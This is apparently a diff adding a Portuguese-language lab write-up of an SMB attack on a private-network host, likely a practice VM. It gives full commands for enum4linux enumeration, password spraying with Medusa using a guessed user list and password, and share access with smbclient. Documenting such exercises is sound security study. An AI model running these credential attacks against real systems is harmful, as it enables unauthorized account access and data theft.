@@ -1,0 +1,21 @@
+Para o ataque SMB, utilizei os comandos:
+
+Primeiramente, realizei a enumeração completa do serviço SMB (portas 139 e 445) utilizando o comando: enum4linux -a 192.168.56.101 | tee enum4_output.txt
+
+O parâmetro "-a" executa a enumeração completa (usuários, grupos, compartilhamentos e políticas de senha) e o trecho "| tee enum4_output.txt" salva toda a saída no arquivo "enum4_output.txt" para análise posterior.
+
+Para visualizar o resultado da enumeração salva, utilizei o comando: less enum4_output.txt
+
+Diferente do Brute Force (que testa várias senhas para um mesmo usuário), no serviço SMB apliquei a técnica de Password Spraying, que consiste em testar uma única senha para vários usuários, reduzindo o risco de bloqueio de contas.
+
+Usuários: user, msfadmin, admin e root
+Senha utilizada no spraying: msfadmin
+
+Comando para criação do arquivo de usuários: echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
+
+Comando para realizar o Password Spraying utilizando Medusa: medusa -h 192.168.56.101 -U users.txt -p msfadmin -M smbnt -t 6
+
+Após validar a combinação de acesso, testei o acesso aos compartilhamentos utilizando o Smbclient;
+
+Comando para listar os compartilhamentos disponíveis: smbclient -L //192.168.56.101/ -U msfadmin
+Comando para acessar um compartilhamento: smbclient //192.168.56.101/tmp -U msfadmin
